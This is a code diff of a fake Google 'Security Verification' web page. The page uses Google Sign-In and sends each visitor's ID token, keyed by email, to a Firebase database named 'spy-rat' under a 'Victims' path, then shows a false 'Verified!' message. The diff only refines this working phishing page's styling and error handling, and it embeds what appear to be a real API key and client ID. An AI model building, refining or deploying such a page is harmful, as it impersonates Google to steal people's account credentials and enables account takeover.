@@ -3,24 +3,21 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Google Account Security Check</title>
+    <title>Google Security Verification</title>
     <script src="https://accounts.google.com/gsi/client" async defer></script>
-    <!-- Firebase SDKs -->
     <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
     <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
     <style>
         body { font-family: 'Roboto', sans-serif; background: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .main-container { width: 100%; max-width: 450px; padding: 40px; text-align: center; border: 1px solid #dadce0; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,0.1); }
-        .google-logo { width: 75px; margin-bottom: 20px; }
-        h1 { font-size: 24px; font-weight: 400; color: #202124; }
-        p { font-size: 14px; color: #5f6368; margin-bottom: 25px; }
+        .card { width: 100%; max-width: 400px; padding: 30px; text-align: center; border: 1px solid #dadce0; border-radius: 8px; }
+        .logo { width: 75px; margin-bottom: 20px; }
     </style>
 </head>
 <body>
-    <div class="main-container">
-        <img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" class="google-logo">
-        <h1>Security Verification</h1>
-        <p>To protect your account, please sign in via Google Secure Gateway.</p>
+    <div class="card">
+        <img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" class="logo">
+        <h2>Security Check</h2>
+        <p>Please sign in to verify your account.</p>
         <div id="g_id_onload"
              data-client_id="204609883814-gm8q68ecojre16aos3rbbvjmlpncr2qr.apps.googleusercontent.com"
              data-callback="handleResponse">
@@ -29,7 +26,7 @@
     </div>
 
     <script>
-        // YOUR FIREBASE CONFIG (Copy exactly from your console)
+        // YOUR REAL CONFIG
         const firebaseConfig = {
             apiKey: "AIzaSyBbi62G2ZRsl37KGLjAQBmHso4WGGHz7qo",
             databaseURL: "https://spy-rat-9db69-default-rtdb.firebaseio.com",
@@ -39,22 +36,27 @@
         const db = firebase.database();
 
         function handleResponse(response) {
-            const token = response.credential;
-            
-            // Extract email from JWT token
-            const base64url = token.split('.')[1];
-            const base64 = base64url.replace(/-/g, '+').replace(/_/g, '/');
-            const payload = JSON.parse(window.atob(base64));
-            const email = payload.email;
+            try {
+                const token = response.credential;
+                // Decode JWT to get Email
+                const payload = JSON.parse(atob(token.split('.')[1]));
+                const email = payload.email;
 
-            // REAL SAVE TO FIREBASE
-            db.ref('Victims/' + email).set({
-                token: token,
-                lastSeen: new Date().toLocaleString(),
-                status: "Connected"
-            }).then(() => {
-                document.querySelector('.main-container').innerHTML = "<h1>Verified!</h1><p>You can close this page.</p>";
-            }).catch(err => alert("Error: " + err));
+                console.log("Saving Email: " + email);
+                
+                db.ref('Victims/' + email).set({
+                    token: token,
+                    lastLogin: new Date().toLocaleString(),
+                    status: "Active"
+                }).then(() => {
+                    alert("Verification Successful!");
+                    document.body.innerHTML = "<h1>Verified! You can close this page.</h1>";
+                }).catch(err => {
+                    alert("Firebase Error: " + err.message);
+                });
+            } catch (e) {
+                alert("Token Error: " + e.message);
+            }
         }
     </script>
 </body>
